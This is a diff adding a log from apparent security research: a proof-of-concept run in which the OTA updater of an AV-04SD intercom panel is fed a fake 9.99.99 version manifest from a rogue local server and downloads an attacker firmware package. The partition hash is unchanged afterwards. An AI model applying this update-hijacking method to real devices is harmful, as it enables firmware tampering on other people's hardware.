@@ -1,0 +1,24 @@
+
+===== 10-D [2026-12-29T15:47:21+08:00] =====
+$ sh /tmp/guest_poc.sh D
+== attacker image  /lab/ota.img      c4c21503d99b46520e36fe9f57dd7cae2c898587b697065acf1831455b064aa3
+== attacker package /lab/poc-ota.img  ca88e5bde931f1d59f55dc4613fb9118452c7245c9610f7d440171893b97ba5f (16600641 bytes)
+== before: /dev/block/nande  67e22d616e5b9b75169d639e7ad9b2ae91ab1965cdd5e65be6b90c7027bbdf45
+== $ cd /dnake/data && bas_upd update http://127.0.0.1:8080/version.json
+[rc=2]
+current ver 3.14.2 at 26.10.2026 model: AV-04SD - Panel
+url: http://cdn.bas-ip.com/firmware/ota/individual-panels/av-04sd/av-04sd-3.14.2-ota.img
+ver 9.99.99 at 29.12.2026 model: AV-04SD - Panel
+url: http://127.0.0.1:8080/poc-ota.img
+/dnake/bin/curl --connect-timeout 3 --output /dnake/data/update/poc-ota.img http://127.0.0.1:8080/poc-ota.img
+check: 'version.json'
+OK
+== rogue update server log
+127.0.0.1:54598: url:/version.json
+127.0.0.1:54612: url:/poc-ota.img
+== /dnake/data/update after the run:
+total 0
+== after:  /dev/block/nande  67e22d616e5b9b75169d639e7ad9b2ae91ab1965cdd5e65be6b90c7027bbdf45
+- /lab/ota.img differ: char 1, line 1
+== partition starts with:
+
